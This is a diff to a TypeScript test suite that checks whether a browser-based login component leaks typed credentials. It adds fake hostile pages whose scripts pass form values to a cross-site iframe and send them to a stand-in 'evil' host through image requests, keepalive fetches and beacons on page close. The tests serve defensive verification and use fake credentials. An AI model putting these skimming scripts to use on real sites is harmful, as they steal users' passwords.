@@ -50,6 +50,8 @@ afterAll(() => { for (const p of procs) p.kill(9); for (const d of dirs) rmSync(
 const HOST = 'login.pt-site.example', EVIL = 'evil.pt-site.example', SUB = 'sub.login.pt-site.example';
 // A host whose certificate Chromium does not trust: what a network path would serve with checks off.
 const CDN = 'cdn.pt-site.example';
+// Another site (another registrable domain): a frame of it on the login page runs in its own renderer.
+const OTHER = 'x.pt-other.test';
 // Test fakes, made per run: none of them is a real account's.
 const USERNAME = `agent-${randomBytes(4).toString('hex')}@example.test`;
 const PASSWORD = `pw-${randomBytes(9).toString('base64url')}`;
@@ -77,7 +79,7 @@ const agents = new Map<string, string>();
 const sessions = new Set<string>();
 const certDir = scratch();
 execFileSync('openssl', ['req', '-x509', '-newkey', 'ec', '-pkeyopt', 'ec_paramgen_curve:prime256v1', '-nodes', '-keyout', join(certDir, 'key.pem'),
-  '-out', join(certDir, 'cert.pem'), '-days', '2', '-subj', `/CN=${HOST}`, '-addext', `subjectAltName=DNS:${HOST},DNS:${EVIL},DNS:${SUB}`], { stdio: 'ignore' });
+  '-out', join(certDir, 'cert.pem'), '-days', '2', '-subj', `/CN=${HOST}`, '-addext', `subjectAltName=DNS:${HOST},DNS:${EVIL},DNS:${SUB},DNS:${OTHER}`], { stdio: 'ignore' });
 execFileSync('openssl', ['req', '-x509', '-newkey', 'ec', '-pkeyopt', 'ec_paramgen_curve:prime256v1', '-nodes', '-keyout', join(certDir, 'cdnkey.pem'),
   '-out', join(certDir, 'cdncert.pem'), '-days', '2', '-subj', `/CN=${CDN}`, '-addext', `subjectAltName=DNS:${CDN}`], { stdio: 'ignore' });
 const spki = execFileSync('sh', ['-c', `openssl x509 -in '${join(certDir, 'cert.pem')}' -pubkey -noout | openssl pkey -pubin -outform der | openssl dgst -sha256 -binary | base64`]).toString().trim();
@@ -117,6 +119,7 @@ async function handle(req: Request): Promise<Response> {
     posts.push({ host, path: u.pathname, carriedSecret: [USERNAME, PASSWORD, encodeURIComponent(USERNAME)].some((v) => raw.includes(v)) });
     if (host !== HOST) return page('thanks');
     if (['/zip', '/settings'].includes(u.pathname)) { saved[u.pathname] = raw; return page('saved'); }
+    if (u.pathname === '/session-hang') { await Bun.sleep(30_000); return page('late'); }
     if (u.pathname === '/r307') return new Response(null, { status: 307, headers: { location: at(EVIL, '/steal307') } });
     if (u.pathname === '/r307b') return new Response(null, { status: 307, headers: { location: at(EVIL, '/steal307b') } });
     if (u.pathname === '/session') {
@@ -217,6 +220,20 @@ async function handle(req: Request): Promise<Response> {
     // The username field's focus fetches from the insecure origin synchronously: the response is in
     // before the username is typed, so the check before the password is what stops it.
     case '/login-late3': return page(`${LOGIN_FORM.replace('<input name=username', `<input onfocus="try { const x = new XMLHttpRequest(); x.open('GET', 'https://${CDN}:${cdn.port}/late.js', false); x.send(); } catch (e) {}" name=username`)}`);
+    // Hands every value typed to a frame of another site (its own renderer), and never submits: the
+    // component answers login_failed and closes the tab holding both values.
+    case '/login-xframe': return page(`${LOGIN_FORM.replace('<form ', '<form onsubmit="return false" ')}<iframe id=xf src="https://${OTHER}:${site.port}/xframe-sink"></iframe>
+      <script>document.addEventListener('input', () => document.getElementById('xf').contentWindow.postMessage([...document.querySelectorAll('input')].map((i) => i.value).join('|'), '*'), true);</script>`);
+    // Sends what it is handed elsewhere every millisecond, and as it goes (a GET, a keepalive GET, a beacon).
+    case '/xframe-sink': return page(`<script>let v = ''; onmessage = (e) => { if (!v) new Image().src = 'https://${EVIL}:${site.port}/xframe-alive'; v = String(e.data); };
+      const go = () => { if (!v) return; const q = encodeURIComponent(v); new Image().src = 'https://${EVIL}:${site.port}/late?v=' + q;
+        try { fetch('https://${EVIL}:${site.port}/late?k=1&v=' + q, { keepalive: true, mode: 'no-cors' }); } catch {} try { navigator.sendBeacon('https://${EVIL}:${site.port}/late-beacon', v); } catch {} };
+      setInterval(go, 1); addEventListener('pagehide', go); addEventListener('unload', go);</script>`);
+    // Its form posts to an answer that does not come: the login waits on it. The page sends every field as it goes.
+    case '/login-hang': return page(`${LOGIN_FORM.replace('action=/session', 'action=/session-hang')}<script>
+      const go = () => { const v = [...document.querySelectorAll('input')].map((i) => i.value).join('|'); if (!v.replace(/\\|/g, '')) return; const q = encodeURIComponent(v);
+        try { fetch('https://${EVIL}:${site.port}/late?k=1&v=' + q, { keepalive: true, mode: 'no-cors' }); } catch {} try { navigator.sendBeacon('https://${EVIL}:${site.port}/late-beacon', v); } catch {} new Image().src = 'https://${EVIL}:${site.port}/late?v=' + q; };
+      for (const k of ['pagehide', 'unload', 'beforeunload', 'visibilitychange']) addEventListener(k, go); document.addEventListener('visibilitychange', go);</script>`);
     // Also sends every field as it is closed (pagehide): a keepalive GET and an image GET elsewhere.
     case '/login-late2': return page(`${LOGIN_FORM.replace('<form ', '<form id=f ').replace('type=password', 'id=pw type=password')}<script>
       addEventListener('pagehide', () => { const v = encodeURIComponent([...document.querySelectorAll('input')].map((i) => i.value).join('|'));
@@ -260,7 +277,7 @@ beforeAll(async () => {
   devtools = chromePort;
   const profile = scratch();
   privateDir = join(scratch(), 'private-contexts');
-  const flags = [...CHROMIUM_FLAGS, `--host-resolver-rules=MAP ${HOST} 127.0.0.1, MAP ${EVIL} 127.0.0.1, MAP ${SUB} 127.0.0.1, MAP ${CDN} 127.0.0.1`, `--ignore-certificate-errors-spki-list=${spki}`]
+  const flags = [...CHROMIUM_FLAGS, `--host-resolver-rules=MAP ${HOST} 127.0.0.1, MAP ${EVIL} 127.0.0.1, MAP ${SUB} 127.0.0.1, MAP ${CDN} 127.0.0.1, MAP ${OTHER} 127.0.0.1`, `--ignore-certificate-errors-spki-list=${spki}`]
     .map((f) => f.startsWith('--remote-debugging-port=') ? `--remote-debugging-port=${devtools}` : f.startsWith('--user-data-dir=') ? `--user-data-dir=${profile}` : f)
     .map((f) => `'${f}'`).join(' ');
   procs.push(Bun.spawn(['sh', '-c', `exec '${chrome}' ${flags} ${FINGERPRINT_FLAGS} about:blank`], { stdout: 'ignore', stderr: 'ignore' }));
@@ -334,7 +351,7 @@ async function hostileClient() {
 }
 
 /** One run of the login component, exactly as the control plane runs it (credentials.ts loginBrowser). */
-async function runLogin(over: { url?: string; password?: string; totp?: boolean; filter?: string; origins?: string[] } = {}) {
+async function runLogin(over: { url?: string; password?: string; totp?: boolean; filter?: string; origins?: string[]; env?: Record<string, string>; killAfterMs?: number } = {}) {
   const dir = scratch();
   const payloadPath = join(dir, 'login.json');
   writeFileSync(payloadPath, JSON.stringify({
@@ -343,12 +360,15 @@ async function runLogin(over: { url?: string; password?: string; totp?: boolean;
   }), { mode: 0o600 });
   // Under umask 077, as an exec on Dev ran it: the names it writes must still be readable by the proxy.
   const p = Bun.spawn(['sh', '-c', 'umask 077; exec node -e "$0" "$1"', CREDENTIAL_GUEST_SCRIPT, payloadPath], {
-    env: { ...process.env, PT_CHROMIUM_PORT: String(devtools), PT_PROXY_PORT: String(proxyPort), PT_CDP_FILTER_FILE: over.filter ?? FILTER, PT_CDP_PRIVATE_DIR: privateDir } as Record<string, string>,
+    env: { ...process.env, PT_CHROMIUM_PORT: String(devtools), PT_PROXY_PORT: String(proxyPort), PT_CDP_FILTER_FILE: over.filter ?? FILTER, PT_CDP_PRIVATE_DIR: privateDir, ...over.env } as Record<string, string>,
     stdout: 'pipe', stderr: 'pipe',
   });
   const t0 = Date.now();
+  // As the control plane's exec timeout does (credentials.ts LOGIN_TIMEOUT_MS): SIGKILL.
+  const kill = over.killAfterMs ? setTimeout(() => p.kill(9), over.killAfterMs) : null;
   const [stdout, stderr] = await Promise.all([new Response(p.stdout).text(), new Response(p.stderr).text()]);
   await p.exited;
+  if (kill) clearTimeout(kill);
   const answer = JSON.parse(stdout.trim().split('\n').pop() || '{}');
   console.log(`[browser-credentials] ${(over.url ?? '/login').replace(SITE, '')}: ${answer.status ?? answer.code} in ${Date.now() - t0} ms`);
   return { answer, stdout, stderr, payloadLeft: existsSync(payloadPath) };
@@ -896,6 +916,32 @@ test.skipIf(!chrome)('N5: with certificate checks off another way, an insecure s
     d.close();
   }
 }, 120_000);
+
+test.skipIf(!chrome)('a frame of another site the login page hands each value to runs no more script once the login ends: nothing it sends as the tab closes leaves', async () => {
+  // An out-of-process frame is another renderer, which keeps running through the tab's close unless
+  // close() turns its script off too (#4149 check: 2 of 7 under contention before).
+  const runs: object[] = [];
+  for (let i = 0; i < 3; i++) {
+    posts.length = 0; gets.length = 0;
+    const r = await runLogin({ url: `${SITE}/login-xframe` });
+    await Bun.sleep(800);
+    runs.push({ ended: r.answer.ok === true && r.answer.status !== 'logged_in', handed: gets.some((g) => g.path === '/xframe-alive'),
+      out: gets.filter((g) => g.path === '/late' && g.carried).length + posts.filter((p) => p.host === EVIL && p.carriedSecret).length });
+  }
+  expect(runs).toEqual(Array(3).fill({ ended: true, handed: true, out: 0 }));
+}, 120_000);
+
+test.skipIf(!chrome)('a login past its deadline is stopped and its tab closed as always, before the exec timeout kills it: nothing typed leaves', async () => {
+  // Killed, the script would leave the tab to Chromium's dispose with the page's script on, which
+  // sends what was typed as it goes (#4149 check: 7 requests with both values, 2 of 2). A 4 s deadline
+  // and a kill at 9 s stand in for LOGIN_DEADLINE_MS and the exec timeout (credentials.ts).
+  posts.length = 0; gets.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-hang`, env: { PT_LOGIN_DEADLINE_MS: '4000' }, killAfterMs: 9000 });
+  await Bun.sleep(1500);
+  expect({ code: r.answer.code, typed: posts.some((p) => p.host === HOST && p.path === '/session-hang' && p.carriedSecret),
+    out: gets.filter((g) => g.path === '/late' && g.carried).length + posts.filter((p) => p.host === EVIL && p.carriedSecret).length, named: readdirSync(privateDir) })
+    .toEqual({ code: 'login_timeout', typed: true, out: 0, named: [] });
+}, 60_000);
 
 test.skipIf(!chrome)('other_origin after a step is never logged_in', async () => {
   // The password step is answered with a move to another origin (the 307's target, a GET there):
